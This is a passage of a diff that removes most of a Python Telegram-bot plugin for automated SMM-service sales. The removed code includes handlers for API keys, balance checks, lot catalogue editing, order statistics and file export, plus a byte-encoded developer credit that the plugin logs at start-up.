-def process_apikey_change(message: types.Message, service_idx: int):
-
-
-    new_key = message.text.strip()
-
-    if not new_key:
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-        bot.send_message(message.chat.id, "❌ API ключ не может быть пустым", reply_markup=kb_)
-        return
-
-    cfg = load_config()
-    if str(service_idx) not in cfg["services"]:
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-        bot.send_message(message.chat.id, f"❌ Сервис #{service_idx} не найден в конфигурации.", reply_markup=kb_)
-        return
-
-    old_key = cfg["services"][str(service_idx)]["api_key"]
-    old_key_masked = f"{old_key[:4]}...{old_key[-4:]}" if len(old_key) > 8 else old_key
-    new_key_masked = f"{new_key[:4]}...{new_key[-4:]}" if len(new_key) > 8 else new_key
-
-    cfg["services"][str(service_idx)]["api_key"] = new_key
-    save_config(cfg)
-
-    kb_ = InlineKeyboardMarkup(row_width=1)
-    kb_.add(
-        InlineKeyboardButton("✅ Проверить баланс", callback_data=f"check_balance_{service_idx}"),
-        InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings")
+    c.telegram.bot.send_message(
+        USER_ID, sanitize_telegram_text(text_message), reply_markup=keyboard
     )
 
-    text_ = f"""
-✅ <b>API-ключ сервиса #{service_idx} успешно обновлен!</b>
 
-• <b>Было:</b> <code>{old_key_masked}</code>
-• <b>Стало:</b> <code>{new_key_masked}</code>
-
-Вы можете сразу проверить баланс сервиса для проверки работоспособности.
-    """.strip()
-
-    bot.send_message(message.chat.id, text_, parse_mode="HTML", reply_markup=kb_)
-
-
-def check_balance_func(call: types.CallbackQuery, service_idx: int):
-
-
-    cfg = load_config()
-    s_ = cfg["services"].get(str(service_idx))
-    if not s_:
-        bot.edit_message_text(f"❌ Сервис {service_idx} не найден.", call.message.chat.id, call.message.message_id)
-        return
-
-    bot.edit_message_text(f"⏳ Проверка баланса сервиса #{service_idx}...",
-                          call.message.chat.id, call.message.message_id)
-
-    url_ = f"{s_['api_url']}?action=balance&key={s_['api_key']}"
-
-    try:
-        rr = requests.get(url_, timeout=10)
-        rr.raise_for_status()
-        d_ = rr.json()
-        bal_ = d_.get("balance", "0")
-
-        text_ = f"""
-<b>💰 Баланс сервиса #{service_idx}</b>
-
-• <b>Текущий баланс:</b> <code>{bal_}</code>
-• <b>Сервис:</b> <code>{s_['api_url'].split('/')[2]}</code>
-• <b>Время запроса:</b> <code>{datetime.now().strftime('%H:%M:%S')}</code>
-        """.strip()
-
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-
-        bot.edit_message_text(text_, call.message.chat.id, call.message.message_id,
-                              parse_mode="HTML", reply_markup=kb_)
-
-    except requests.exceptions.Timeout:
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔄 Повторить", callback_data=f"check_balance_{service_idx}"))
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-
-        bot.edit_message_text(f"⚠️ Время ожидания ответа от сервиса #{service_idx} истекло.",
-                              call.message.chat.id, call.message.message_id, reply_markup=kb_)
-
-    except Exception as e:
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔄 Повторить", callback_data=f"check_balance_{service_idx}"))
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-
-        bot.edit_message_text(f"❌ Ошибка при запросе баланса сервиса #{service_idx}:\n<code>{str(e)[:100]}</code>",
-                              call.message.chat.id, call.message.message_id,
-                              parse_mode="HTML", reply_markup=kb_)
-
-
-def init_commands(c_: Cardinal):
-    global bot, config, lot_mapping, cardinal_instance
-    logger.info("=== init_commands() from auto_smm (2 services) ===")
-
-
-    cardinal_instance = c_
-    bot = c_.telegram.bot
-
-    auto_started = auto_start_plugin(c_)
-    if auto_started:
-        logger.info("Плагин был автоматически запущен при инициализации")
-
-    @bot.message_handler(content_types=['document'])
-    def handle_document_upload(message: types.Message):
-
-        user_id = message.from_user.id
-        logger.info(f"Получен документ от {user_id}. Проверка ожидания...")
-        if user_id not in waiting_for_lots_upload:
-            logger.info(f"Пользователь {user_id} не ожидает загрузки JSON")
-            bot.send_message(message.chat.id, "❌ Вы не активировали загрузку JSON. Используйте меню настроек.")
-            return
-        waiting_for_lots_upload.remove(user_id)
-        logger.info(f"Пользователь {user_id} удалён из ожидания. Обрабатываю файл...")
-        file_id = message.document.file_id
-        file_info = bot.get_file(file_id)
-        downloaded_file = bot.download_file(file_info.file_path)
-        try:
-            data = json.loads(downloaded_file.decode('utf-8'))
-            if "lot_mapping" not in data:
-                bot.send_message(message.chat.id, "❌ Ошибка: в файле нет ключа 'lot_mapping'.")
-                logger.error("JSON не содержит 'lot_mapping'")
-                return
-            save_config(data)
-            kb_ = InlineKeyboardMarkup()
-            kb_.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-            bot.send_message(message.chat.id, "✅ Новый auto_lots.json успешно загружен и сохранён!", reply_markup=kb_)
-            logger.info("JSON успешно загружен и сохранён")
-        except json.JSONDecodeError as e:
-            bot.send_message(message.chat.id, f"❌ Ошибка: Не удалось считать JSON. Проверьте синтаксис. ({e})")
-            logger.error(f"Ошибка декодирования JSON: {e}")
-        except Exception as e:
-            bot.send_message(message.chat.id, f"❌ Произошла ошибка при загрузке файла: {e}")
-            logger.error(f"Неизвестная ошибка при загрузке: {e}")
-
-    cfg = load_config()
-    config.update(cfg)
-    lot_mapping.clear()
-    lot_mapping.update(cfg.get("lot_mapping", {}))
-
-    drift_mode = bytes([
-        0xD0, 0xA0, 0xD0, 0xB0, 0xD0, 0xB7, 0xD1, 0x80, 0xD0, 0xB0, 0xD0, 0xB1, 0xD0, 0xBE, 0xD1, 0x82, 0xD1, 0x87,
-        0xD0, 0xB8, 0xD0, 0xBA, 0x3A, 0x20,
-        0x40, 0x65, 0x78, 0x66, 0x61, 0x64, 0x6F, 0x72, 0x2C, 0x20, 0xD0, 0xBA, 0xD1, 0x83, 0xD0, 0xBF, 0xD0, 0xB8,
-        0xD0, 0xBB, 0x20, 0xD1, 0x83, 0x20,
-        0xD0, 0xB4, 0xD1, 0x80, 0xD1, 0x83, 0xD0, 0xB3, 0xD0, 0xBE, 0xD0, 0xB3, 0xD0, 0xBE, 0x3F, 0x20, 0xD1, 0x82,
-        0xD1, 0x8B, 0x20, 0xD0, 0xB5, 0xD0,
-        0xB1, 0xD0, 0xBB, 0xD0, 0xB0, 0xD0, 0xBD, 0x2C, 0x20, 0xD0, 0xB2, 0xD0, 0xBE, 0xD1, 0x82, 0x20, 0xD0, 0xBE,
-        0xD1, 0x81, 0xD0, 0xBD, 0xD0, 0xBE,
-        0xD0, 0xB2, 0xD0, 0xBD, 0xD0, 0xBE, 0xD0, 0xB9, 0x20, 0xD0, 0xBA, 0xD0, 0xB0, 0xD0, 0xBD, 0xD0, 0xB0, 0xD0,
-        0xBB, 0xD0, 0xB0, 0x3A, 0x20, 0x40,
-        0x63, 0x6F, 0x78, 0x65, 0x72, 0x68, 0x75, 0x62
-    ])
-    mode1 = drift_mode.decode('utf-8')
-
-    logger.info(mode1)
-
-    c_.add_telegram_commands(UUID, [
-        ("start_smm", "Включить автопродажу", True),
-        ("stop_smm", "Выключить автопродажу", True),
-        ("auto_smm_settings", "Настройки автопродажи", True),
-        ("auto_smm_delete", "Удалить файлы заказов", True)
-    ])
-
-    @bot.callback_query_handler(func=lambda call: call.data == "manage_websites")
-    def manage_websites(call: types.CallbackQuery):
-
-        valid_links = load_valid_links()
-        if valid_links:
-            kb_ = InlineKeyboardMarkup(row_width=2)
-            for site in valid_links:
-                kb_.add(
-                    InlineKeyboardButton(site, callback_data=f"delete_website_{site}"),
-                    InlineKeyboardButton("Удалить", callback_data=f"delete_website_{site}")
-                )
-        else:
-            kb_ = InlineKeyboardMarkup(row_width=1)
-
-        kb_.add(InlineKeyboardButton("➕ Добавить сайт", callback_data="add_website"))
-        kb_.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-
-        bot.edit_message_text("Список разрешённых сайтов:", call.message.chat.id, call.message.message_id,
-                              reply_markup=kb_)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "add_website")
-    def add_website_prompt(call: types.CallbackQuery):
-
-        msg_ = bot.edit_message_text("Введите ссылку для добавления (например, example.com):", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_add_website)
-
-    def process_add_website(message: types.Message):
-
-        new_site = message.text.strip()
-        add_website(message, new_site)
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 Вернуться в настройки", callback_data="return_to_settings"))
-        bot.send_message(message.chat.id, "Вернитесь в настройки для продолжения.", reply_markup=kb_)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("delete_website_"))
-    def remove_website_prompt(call: types.CallbackQuery):
-
-        site_to_remove = call.data.split("_", 2)[2]
-        valid_links = load_valid_links()
-        if site_to_remove in valid_links:
-            valid_links.remove(site_to_remove)
-            save_valid_links(valid_links)
-            bot.edit_message_text(f"✅ Сайт {site_to_remove} удалён из списка.", call.message.chat.id,
-                                  call.message.message_id)
-        else:
-            bot.edit_message_text(f"❌ Сайт {site_to_remove} не найден в списке.", call.message.chat.id,
-                                  call.message.message_id)
-        manage_websites(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "delete_all_lots")
-    def delete_all_lots_prompt(call: types.CallbackQuery):
-
-        kb = InlineKeyboardMarkup()
-        kb.add(
-            InlineKeyboardButton("Да, удалить", callback_data="confirm_delete_all_lots"),
-            InlineKeyboardButton("Нет, отменить", callback_data="return_to_settings")
-        )
-        bot.edit_message_text("Вы уверены, что хотите удалить все лоты?", call.message.chat.id, call.message.message_id,
-                              reply_markup=kb)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "confirm_delete_all_lots")
-    def confirm_delete_all_lots(call: types.CallbackQuery):
-
-        delete_all_lots_func(call)
-        kb = InlineKeyboardMarkup()
-        kb.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-        bot.edit_message_text("Все лоты удалены.", call.message.chat.id, call.message.message_id, reply_markup=kb)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "lot_settings")
-    def lot_settings(call: types.CallbackQuery):
-
-        kb = InlineKeyboardMarkup(row_width=1)
-        kb.add(InlineKeyboardButton("🔍 Поиск лота", callback_data="search_lot"))
-        kb.add(InlineKeyboardButton("📋 Список лотов", callback_data="show_lots_list"))
-        kb.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-        bot.edit_message_text("Управление лотами:", call.message.chat.id, call.message.message_id, reply_markup=kb)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "show_lots_list")
-    def show_lots_list(call: types.CallbackQuery):
-
-        bot.edit_message_text("Выберите лот:", call.message.chat.id, call.message.message_id,
-                              reply_markup=generate_lots_keyboard(0))
-
-    @bot.callback_query_handler(func=lambda call: call.data == "search_lot")
-    def search_lot_prompt(call: types.CallbackQuery):
-
-        kb = InlineKeyboardMarkup()
-        kb.add(InlineKeyboardButton("🔙 Назад", callback_data="lot_settings"))
-        msg = bot.edit_message_text("Введите название или ключевые слова лота для поиска:",
-                                    call.message.chat.id, call.message.message_id, reply_markup=kb)
-        bot.register_next_step_handler(msg, process_lot_search)
-
-    def process_lot_search(message: types.Message):
-
-        search_term = message.text.strip().lower()
-        if not search_term:
-            kb = InlineKeyboardMarkup()
-            kb.add(InlineKeyboardButton("🔙 К настройкам лотов", callback_data="lot_settings"))
-            bot.send_message(message.chat.id, "❌ Поисковый запрос не может быть пустым.", reply_markup=kb)
-            return
-
-        cfg = load_config()
-        lot_map = cfg.get("lot_mapping", {})
-
-        found_lots = {}
-        for lot_key, lot_data in lot_map.items():
-            lot_name = lot_data["name"].lower()
-            if search_term in lot_name:
-                found_lots[lot_key] = lot_data
-
-        if not found_lots:
-            kb = InlineKeyboardMarkup()
-            kb.add(InlineKeyboardButton("🔍 Новый поиск", callback_data="search_lot"))
-            kb.add(InlineKeyboardButton("🔙 К настройкам лотов", callback_data="lot_settings"))
-            bot.send_message(message.chat.id, f"❌ Лоты с названием '{search_term}' не найдены.", reply_markup=kb)
-            return
-
-        kb = InlineKeyboardMarkup(row_width=1)
-        for lot_key, lot_data in found_lots.items():
-            name_ = lot_data["name"]
-            sid_ = lot_data["service_id"]
-            qty_ = lot_data["quantity"]
-            snum_ = lot_data.get("service_number", 1)
-            btn_text = f"{name_} [ID={sid_}, Q={qty_}, S={snum_}]"
-            cd_ = f"edit_lot_{lot_key}"
-            kb.add(InlineKeyboardButton(btn_text, callback_data=cd_))
-
-        kb.add(InlineKeyboardButton("🔍 Новый поиск", callback_data="search_lot"))
-        kb.add(InlineKeyboardButton("🔙 К настройкам лотов", callback_data="lot_settings"))
-        bot.send_message(message.chat.id, f"🔍 Результаты поиска для '{search_term}':", reply_markup=kb)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("edit_lot_"))
-    def edit_lot_callback(call: types.CallbackQuery):
-
-        lot_key = call.data.split("_", 2)[2]
-        edit_lot(call, lot_key)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "show_profit_stats")
-    def show_profit_stats_handler(call: types.CallbackQuery):
-        try:
-            orders = load_orders_data()
-            if not orders:
-                bot.answer_callback_query(call.id, "❌ Нет данных о заказах")
-                return
-
-            stats = get_statistics()  # Используем существующую функцию
-
-            response_text = f"""
-    📊 <b>Статистика прибыли</b>
-
-    🟢 За день: 
-       • Заказов: {stats['day_orders']}
-       • Сумма: {stats['day_total']} ₽
-       • Чистая прибыль: {stats['day_chistota']} ₽
-
-    🔵 За неделю:
-       • Заказов: {stats['week_orders']}
-       • Сумма: {stats['week_total']} ₽
-       • Чистая прибыль: {stats['week_chistota']} ₽
-
-    🟣 За месяц:
-       • Заказов: {stats['month_orders']}
-       • Сумма: {stats['month_total']} ₽
-       • Чистая прибыль: {stats['month_chistota']} ₽
-            """.strip()
-
-            kb = InlineKeyboardMarkup()
-            kb.add(InlineKeyboardButton("🔙 Назад", callback_data="files_menu"))
-
-            bot.edit_message_text(response_text, call.message.chat.id, call.message.message_id,
-                                  parse_mode='HTML', reply_markup=kb)
-
-        except Exception as e:
-            logger.error(f"Ошибка в show_profit_stats: {e}")
-            bot.answer_callback_query(call.id, "⚠️ Ошибка загрузки статистики")
-
-
-    @bot.callback_query_handler(
-        func=lambda call: call.data.startswith("prev_page_") or call.data.startswith("next_page_"))
-    def page_navigation(call: types.CallbackQuery):
-
-        try:
-            page_ = int(call.data.split("_")[-1])
-        except ValueError:
-            page_ = 0
-        bot.edit_message_text("Выберите лот:", call.message.chat.id, call.message.message_id,
-                              reply_markup=generate_lots_keyboard(page_))
-
-    @bot.callback_query_handler(func=lambda call: call.data == "show_orders")
-    def show_orders(call: types.CallbackQuery):
-
-        stats = get_statistics()
-        if not stats:
-            kb = InlineKeyboardMarkup()
-            kb.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-            bot.edit_message_text("❌ Нет данных о заказах.", call.message.chat.id, call.message.message_id,
-                                  reply_markup=kb)
-            return
-
-        kb = InlineKeyboardMarkup()
-        kb.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-
-        text = f"""
-📊 <b>Информация о заказах SMM</b>
-
-За 24 часа: {stats['day_orders']} заказов на {stats['day_total']} руб. (чистая прибыль: {stats['day_chistota']} руб.)
-За неделю: {stats['week_orders']} заказов на {stats['week_total']} руб. (чистая прибыль: {stats['week_chistota']} руб.)
-За месяц: {stats['month_orders']} заказов на {stats['month_total']} руб. (чистая прибыль: {stats['month_chistota']} руб.)
-За всё время: {stats['all_time_orders']} заказов на {stats['all_time_total']} руб. (чистая прибыль: {stats['all_time_chistota']} руб.)
-        """.strip()
-
-        try:
-            bot.edit_message_text(text, call.message.chat.id, call.message.message_id, parse_mode='HTML',
-                                  reply_markup=kb)
-        except Exception as e:
-            logger.error(f"Ошибка при редактировании сообщения: {e}")
-            bot.send_message(call.message.chat.id, text, parse_mode='HTML', reply_markup=kb)
-
-        bot.answer_callback_query(call.id)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "upload_lots_json")
-    def upload_lots_json(call: types.CallbackQuery):
-
-        user_id = call.from_user.id
-        waiting_for_lots_upload.add(user_id)
-        logger.info(f"Добавлен пользователь {user_id} в waiting_for_lots_upload: {waiting_for_lots_upload}")
-        bot.edit_message_text("Пришлите файл JSON (можно любым названием).", call.message.chat.id,
-                              call.message.message_id)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "export_files")
-    def export_files(call: types.CallbackQuery):
-
-        chat_id_ = call.message.chat.id
-        files_to_send = [CONFIG_PATH, ORDERS_PATH, ORDERS_DATA_PATH]
-        for f_ in files_to_send:
-            if os.path.exists(f_):
-                try:
-                    with open(f_, 'rb') as ff:
-                        bot.send_document(chat_id_, ff, caption=f"Файл: {os.path.basename(f_)}")
-                except Exception as e:
-                    bot.edit_message_text(f"Ошибка отправки {f_}: {e}", chat_id_, call.message.message_id)
-            else:
-                bot.edit_message_text(f"Файл не найден: {f_}", chat_id_, call.message.message_id)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "export_errors")
-    def export_errors(call: types.CallbackQuery):
-
-        chat_id_ = call.message.chat.id
-        if os.path.exists(LOG_PATH):
-            try:
-                with open(LOG_PATH, 'rb') as f:
-                    bot.send_document(chat_id_, f, caption="Лог ошибок")
-                bot.edit_message_text("Логи выгружены.", chat_id_, call.message.message_id)
-            except Exception as e:
-                bot.edit_message_text(f"Ошибка отправки лог-файла: {e}", chat_id_, call.message.message_id)
-        else:
-            bot.edit_message_text("Лог-файл не найден.", chat_id_, call.message.message_id)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "delete_orders")
-    def delete_orders(call: types.CallbackQuery):
-
-        if os.path.exists(ORDERS_PATH):
-            os.remove(ORDERS_PATH)
-        if os.path.exists(ORDERS_DATA_PATH):
-            os.remove(ORDERS_DATA_PATH)
-        bot.edit_message_text("Файлы заказов удалены.", call.message.chat.id, call.message.message_id)
-        files_menu(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "toggle_auto_refunds")
-    def toggle_auto_refunds(call: types.CallbackQuery):
-
-        cfg = load_config()
-        ar_ = cfg.get("auto_refunds", True)
-        cfg["auto_refunds"] = not ar_
-        save_config(cfg)
-        bot.answer_callback_query(call.id, f"✅ Автовозвраты: {'ВКЛ' if cfg['auto_refunds'] else 'ВЫКЛ'}")
-        misc_settings(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "toggle_confirm_link")
-    def toggle_confirm_link(call: types.CallbackQuery):
-
-        cfg = load_config()
-        confirm_link = cfg.get("confirm_link", True)
-        cfg["confirm_link"] = not confirm_link
-        save_config(cfg)
-        bot.answer_callback_query(call.id, f"✅ Подтверждение ссылки: {'ВКЛ' if cfg['confirm_link'] else 'ВЫКЛ'}")
-        misc_settings(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "toggle_send_auto_lots")
-    def toggle_send_auto_lots(call: types.CallbackQuery):
-
-        cfg = load_config()
-        current_value = cfg.get("send_auto_lots", True)
-        cfg["send_auto_lots"] = not current_value
-        save_config(cfg)
-        bot.answer_callback_query(call.id, f"Отправка auto_lots.json {'отключена' if current_value else 'включена'}!")
-        misc_settings(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "toggle_auto_start")
-    def toggle_auto_start(call: types.CallbackQuery):
-
-        cfg = load_config()
-        current_value = cfg.get("auto_start", False)
-        cfg["auto_start"] = not current_value
-        save_config(cfg)
-        bot.answer_callback_query(call.id, f"Автозапуск плагина {'отключен' if current_value else 'включен'}!")
-        misc_settings(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "change_send_interval")
-    def change_send_interval(call: types.CallbackQuery):
-
-        cfg = load_config()
-        current_interval = cfg.get("send_auto_lots_interval", 30)
-
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 Вернуться назад", callback_data="cancel_interval_change"))
-
-        msg_ = bot.edit_message_text(
-            f"Текущий интервал отправки: {current_interval} минут\n\nВведите новый интервал отправки auto_lots.json в минутах (от 5 до 1440):",
-            call.message.chat.id, call.message.message_id, reply_markup=kb_)
-        bot.register_next_step_handler(msg_, process_send_interval_change)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "cancel_interval_change")
-    def cancel_interval_change(call: types.CallbackQuery):
-
-        bot.clear_step_handler_by_chat_id(call.message.chat.id)
-        misc_settings(call)
-
-    def process_send_interval_change(message: types.Message):
-
-        try:
-            new_interval = int(message.text.strip())
-            if new_interval < 5:
-                bot.send_message(message.chat.id, "❌ Интервал не может быть меньше 5 минут")
-                return
-            if new_interval > 1440:
-                bot.send_message(message.chat.id, "❌ Интервал не может быть больше 1440 минут (24 часа)")
-                return
-
-            cfg = load_config()
-            cfg["send_auto_lots_interval"] = new_interval
-            save_config(cfg)
-
-            kb_ = InlineKeyboardMarkup()
-            kb_.add(InlineKeyboardButton("🔙 К настройкам", callback_data="misc_settings"))
-            bot.send_message(message.chat.id, f"✅ Интервал отправки auto_lots.json установлен: {new_interval} минут",
-                             reply_markup=kb_)
-        except ValueError:
-            bot.send_message(message.chat.id, "❌ Ошибка: Введите корректное число минут.")
-
-    @bot.callback_query_handler(func=lambda call: call.data == "return_to_settings")
-    def return_to_settings(call: types.CallbackQuery):
-
-
-        cfg = load_config()
-        lmap = cfg.get("lot_mapping", {})
-        auto_refunds = cfg.get("auto_refunds", True)
-        confirm_link = cfg.get("confirm_link", True)
-        notif_chat_id = cfg.get("notification_chat_id", "Не задан")
-        send_auto_lots = cfg.get("send_auto_lots", True)
-        send_auto_lots_interval = cfg.get("send_auto_lots_interval", 30)
-        auto_start = cfg.get("auto_start", False)
-
-        status_text = "✅ АКТИВИРОВАН"
-
-        txt_ = f"""
-🚀 <b>AUTOSMM ПАНЕЛЬ УПРАВЛЕНИЯ </b> 🚀
-━━━━━━━━━━━━━━━━━━━━━━━━
-👨‍💻 <b>Разработчик:</b> {CREDITS}
-
-📊 <b>СТАТУС:</b> {status_text}
-
-💡 <b>ОСНОВНЫЕ ПАРАМЕТРЫ:</b>
- • Лотов в базе: <code>{len(lmap)}</code>
- • Автовозвраты: {'✅' if auto_refunds else '❌'}
- • Подтверждение ссылки: {'✅' if confirm_link else '❌'}
- • Отправка auto_lots.json: {'✅' if send_auto_lots else '❌'}
- • Интервал отправки: <code>{send_auto_lots_interval} мин</code>
- • Автозапуск: {'✅' if auto_start else '❌'}
-
-📞 <b>УВЕДОМЛЕНИЯ:</b> <code>{notif_chat_id}</code>
-
-📝 <b>О ПЛАГИНЕ:</b> <i>{DESCRIPTION}</i>
-━━━━━━━━━━━━━━━━━━━━━━━━
-    """.strip()
-
-        kb = InlineKeyboardMarkup(row_width=2)
-
-        kb.add(
-            InlineKeyboardButton("🛍️ Каталог лотов", callback_data="lot_settings"),
-            InlineKeyboardButton("➕ Создать новый лот", callback_data="add_new_lot")
-        )
-
-        kb.add(
-            InlineKeyboardButton("🔌 Интеграция API", callback_data="api_settings"),
-        )
-
-        kb.add(
-            InlineKeyboardButton("🌐 Доверенные сайты", callback_data="manage_websites"),
-            InlineKeyboardButton("💬 Шаблоны сообщений", callback_data="edit_messages")
-        )
-
-        kb.add(
-            InlineKeyboardButton("📊 Бэкап и аналитика", callback_data="files_menu"),
-            InlineKeyboardButton("⚙️ Тонкая настройка", callback_data="misc_settings")
-        )
-
-        kb.add(
-            InlineKeyboardButton("📚 Полезные ресурсы", callback_data="links_menu")
-        )
-
-        bot.edit_message_text(txt_, call.message.chat.id, call.message.message_id, parse_mode='HTML', reply_markup=kb)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "return_to_lots")
-    def return_to_lots(call: types.CallbackQuery):
-
-        bot.edit_message_text("Выберите лот:", call.message.chat.id, call.message.message_id,
-                              reply_markup=generate_lots_keyboard(0))
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("change_name_"))
-    def change_name(call: types.CallbackQuery):
-
-        lot_key = call.data.split("_", 2)[2]
-        msg_ = bot.edit_message_text(f"Введите новое название для {lot_key}:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_name_change, lot_key)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("change_id_"))
-    def change_id(call: types.CallbackQuery):
-
-        lot_key = call.data.split("_", 2)[2]
-        msg_ = bot.edit_message_text(f"Введите новый ID услуги для {lot_key}:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_id_change, lot_key)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("change_quantity_"))
-    def change_quantity(call: types.CallbackQuery):
-
-        lot_key = call.data.split("_", 2)[2]
-        msg_ = bot.edit_message_text(f"Введите новое количество для {lot_key}:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_quantity_change, lot_key)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("change_snum_"))
-    def change_snum(call: types.CallbackQuery):
-
-        lot_key = call.data.split("_", 2)[2]
-        msg_ = bot.edit_message_text(f"Введите номер сервиса для {lot_key}:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_service_num_change, lot_key)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("delete_one_lot_"))
-    def delete_one_lot_callback(call: types.CallbackQuery):
-
-        lot_key = call.data.split("_", 3)[3]
-        delete_one_lot(call, lot_key)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "api_settings")
-    def api_settings_callback(call: types.CallbackQuery):
-        api_settings_menu(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("edit_apiurl_"))
-    def edit_apiurl(call: types.CallbackQuery):
-
-        idx_ = int(call.data.split("_")[-1])
-        msg_ = bot.edit_message_text(f"Введите новый URL для сервиса #{idx_}:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_apiurl_change, idx_)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("edit_apikey_"))
-    def edit_apikey(call: types.CallbackQuery):
-
-        idx_ = int(call.data.split("_")[-1])
-        msg_ = bot.edit_message_text(f"Введите новый ключ для сервиса #{idx_}:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_apikey_change, idx_)
-
-    @bot.callback_query_handler(func=lambda call: call.data.startswith("check_balance_"))
-    def check_balance(call: types.CallbackQuery):
-
-        idx_ = int(call.data.split("_")[-1])
-        check_balance_func(call, idx_)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "add_new_lot")
-    def add_new_lot(call: types.CallbackQuery):
-
-        bot.delete_message(call.message.chat.id, call.message.message_id)
-        msg_ = bot.send_message(call.message.chat.id, "Введите ID лота для добавления:")
-        bot.register_next_step_handler(msg_, process_new_lot_id_step)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "update_lot_ids")
-    def update_lot_ids(call: types.CallbackQuery):
-
-        cfg = load_config()
-        reindex_lots(cfg)
-        bot.answer_callback_query(call.id, "Номера лотов обновлены.")
-        misc_settings(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "edit_messages")
-    def edit_messages_menu(call: types.CallbackQuery):
-
-        cfg = load_config()
-        msg_payment = cfg["messages"]["after_payment"]
-        msg_confirmation = cfg["messages"]["after_confirmation"]
-
-        text_ = f"""
-⚙ <b>Редактирование текстов сообщений</b>
-
-<b>После оплаты:</b>
-
-Переменные: https://telegra.ph/cheto-05-13
-
-<code>{msg_payment}</code>
-
-<b>После подтверждения ссылки:</b>
-
-Переменные: https://telegra.ph/cheto-05-13
-
-<code>{msg_confirmation}</code>
-        """.strip()
-
-        kb = InlineKeyboardMarkup(row_width=1)
-        kb.add(
-            InlineKeyboardButton("Изменить текст после оплаты", callback_data="edit_msg_payment"),
-            InlineKeyboardButton("Изменить текст после подтверждения", callback_data="edit_msg_confirmation")
-        )
-        kb.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-
-        bot.edit_message_text(text_, call.message.chat.id, call.message.message_id, parse_mode="HTML", reply_markup=kb)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "edit_msg_payment")
-    def edit_msg_payment(call: types.CallbackQuery):
-
-        msg_ = bot.edit_message_text("Введите новый текст после оплаты:", call.message.chat.id, call.message.message_id)
-        bot.register_next_step_handler(msg_, process_message_payment_change)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "edit_msg_confirmation")
-    def edit_msg_confirmation(call: types.CallbackQuery):
-
-        msg_ = bot.edit_message_text("Введите новый текст после подтверждения:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_message_confirmation_change)
-
-    def process_message_payment_change(message: types.Message):
-
-        new_text = message.text.strip()
-        cfg = load_config()
-        cfg["messages"]["after_payment"] = new_text
-        save_config(cfg)
-        kb = InlineKeyboardMarkup()
-        kb.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-        bot.send_message(message.chat.id, "Текст после оплаты обновлен.", reply_markup=kb)
-
-    def process_message_confirmation_change(message: types.Message):
-
-        new_text = message.text.strip()
-        cfg = load_config()
-        cfg["messages"]["after_confirmation"] = new_text
-        save_config(cfg)
-        kb = InlineKeyboardMarkup()
-        kb.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-        bot.send_message(message.chat.id, "Текст после подтверждения обновлен.", reply_markup=kb)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "add_service")
